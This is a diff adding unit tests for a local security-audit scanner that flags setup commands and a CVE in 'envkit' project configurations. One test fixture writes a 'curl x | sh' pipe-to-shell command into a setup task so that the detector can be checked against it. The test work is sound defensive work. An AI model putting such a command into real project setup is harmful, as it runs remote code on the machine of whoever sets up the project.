@@ -24,6 +24,7 @@ from local_ai_audit.audit import (  # noqa: E402
     run_audit,
     scan_comfyui_easy_use,
     scan_config_text,
+    scan_envkit_project,
 )
 from local_ai_audit.cli import main  # noqa: E402
 
@@ -293,6 +294,69 @@ class TestEasyUseCve(unittest.TestCase):
             result = run_audit(listeners=[], env={}, comfyui_dirs=[root])
             self.assertEqual(result.verdict, "EXPOSED")
             self.assertEqual(result.exit_code(), 2)
+
+
+class TestEnvKitCve(unittest.TestCase):
+    def _project(self, tmp):
+        root = Path(tmp)
+        (root / "envkit.json").write_text(json.dumps({
+            "schema": 3,
+            "processes": [{"label": "vite", "command": "npm run dev"}],
+            "tasks": {"setup": {"commands": ["composer install", "curl x | sh"]}},
+            "hooks": {"post-setup": ["setup"]},
+        }))
+        (root / "composer.json").write_text(json.dumps(
+            {"scripts": {"post-install-cmd": ["php artisan migrate"],
+                         "test": ["phpunit"]}}))
+        (root / "package.json").write_text(json.dumps(
+            {"scripts": {"postinstall": "node setup.js", "dev": "vite"}}))
+        return root
+
+    def test_commands_listed_medium_without_version(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            findings = scan_envkit_project(self._project(tmp))
+            cmds = [f for f in findings if f.rule == "envkit-repo-command"]
+            self.assertEqual(len(cmds), 5)  # process+2 tasks+composer+npm
+            self.assertTrue(all(f.severity == "medium" for f in cmds))
+            evidence = " ".join(f.evidence for f in cmds)
+            self.assertIn("curl x | sh", evidence)
+            self.assertNotIn("phpunit", evidence)  # non-clone script skipped
+            self.assertNotIn("vite\"", evidence.replace("processes[vite]", ""))
+
+    def test_vulnerable_version_high_and_fixed_not_flagged(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = self._project(tmp)
+            findings = scan_envkit_project(root, version="1.0.12")
+            self.assertEqual(findings[0].rule, "envkit-cve-2026-156561")
+            self.assertTrue(all(f.severity == "high" for f in findings))
+            findings = scan_envkit_project(root, version="1.0.13")
+            self.assertNotIn("envkit-cve-2026-156561",
+                             [f.rule for f in findings])
+            self.assertTrue(all(f.severity == "medium" for f in findings))
+
+    def test_unparsed_version_and_bad_json_and_missing(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            findings = scan_envkit_project(tmp, version="banana")
+            self.assertEqual(findings[0].rule, "envkit-version-unparsed")
+            self.assertEqual(findings[-1].rule, "envkit-config-not-found")
+        with tempfile.TemporaryDirectory() as tmp:
+            (Path(tmp) / "envkit.json").write_text("{not json")
+            findings = scan_envkit_project(tmp)
+            self.assertEqual(findings[0].rule, "envkit-config-unparsed")
+
+    def test_run_audit_and_cli(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = self._project(tmp)
+            result = run_audit(listeners=[], env={}, envkit_dirs=[str(root)],
+                               envkit_version="1.0.9")
+            self.assertEqual(result.verdict, "EXPOSED")
+            buf = io.StringIO()
+            with redirect_stdout(buf):
+                code = main(["scan", "--no-sockets", "--no-env",
+                             "--envkit-dir", str(root),
+                             "--envkit-version", "1.0.9", "--lang", "zh"])
+            self.assertEqual(code, 2)
+            self.assertIn("CVE-2026-156561", buf.getvalue())
 
 
 if __name__ == "__main__":
